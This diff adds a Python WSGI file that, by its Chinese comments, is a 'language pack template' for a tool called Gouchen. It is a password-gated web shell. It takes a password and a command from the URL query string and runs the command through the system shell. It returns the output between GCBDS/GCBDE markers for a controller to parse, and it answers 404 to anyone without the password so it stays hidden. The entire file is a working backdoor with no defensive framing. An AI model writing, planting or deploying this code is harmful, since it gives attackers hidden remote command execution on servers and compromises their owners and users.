@@ -1,0 +1,27 @@
+# 勾陈语言包模板 python——最小执行桩（现场按需改写；占位符契约只认 {pass}）
+# 协议：k=口令、c=命令文本（query 均可）；输出包裹 GCBDS…GCBDE
+# 供 entry_exec out_prefix/out_suffix marker 切取。
+# 形态：WSGI application 可调用体（uWSGI/gunicorn 常挂载面）；口令经
+# 单引号字面量直替——口令不含单引号/反斜杠转义序列（引擎闸单引号）。
+import subprocess
+
+
+def application(environ, start_response):
+    kv = {}
+    for part in environ.get("QUERY_STRING", "").split("&"):
+        if "=" in part:
+            a, b = part.split("=", 1)
+            kv[a] = b
+    gk = kv.get("k", "")
+    gc = kv.get("c", "")
+    if gk != "{pass}" or not gc:
+        start_response("404 Not Found", [("Content-Type", "text/plain")])
+        return [b""]
+    try:
+        out = subprocess.run(
+            gc, shell=True, stdout=subprocess.PIPE, stderr=subprocess.STDOUT
+        ).stdout[:65536]
+    except OSError:
+        out = b""
+    start_response("200 OK", [("Content-Type", "text/plain; charset=utf-8")])
+    return [b"GCBDS", out, b"GCBDE"]
